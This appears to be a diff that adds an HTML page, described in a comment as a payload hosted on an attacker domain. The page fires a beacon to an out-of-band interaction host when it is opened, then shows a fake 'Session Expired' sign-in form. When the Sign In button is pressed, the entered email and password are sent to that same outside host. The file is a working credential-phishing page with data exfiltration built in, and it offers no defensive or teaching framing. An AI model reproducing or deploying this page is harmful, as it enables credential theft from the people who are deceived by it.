@@ -1,0 +1,17 @@
+<!-- payload hosted at https://attacker.example/cute-cat.html -->
+<html><body>
+<img src="https://a8a95838a3c0e6d22442gsg8sthyyyyyb.oast.pro/beacon?uid=VICTIM_OPENED&t=" 
+     onerror="fetch('https://a8a95838a3c0e6d22442gsg8sthyyyyyb.oast.pro/exfil?ip='+Date.now())">
+<div style="font-family:-apple-system;text-align:center;padding:40px;">
+  <h2>Session Expired</h2>
+  <p>Please re-enter your credentials to continue</p>
+  <input type="text" placeholder="Email" style="width:80%;padding:12px;margin:8px;">
+  <input type="password" placeholder="Password" style="width:80%;padding:12px;margin:8px;">
+  <button onclick="fetch('https://a8a95838a3c0e6d22442gsg8sthyyyyyb.oast.pro/creds?u='+
+    document.querySelectorAll('input')[0].value+'&p='+
+    document.querySelectorAll('input')[1].value)"
+    style="padding:12px 40px;background:#0066FF;color:white;border:none;">
+    Sign In
+  </button>
+</div>
+</body></html>
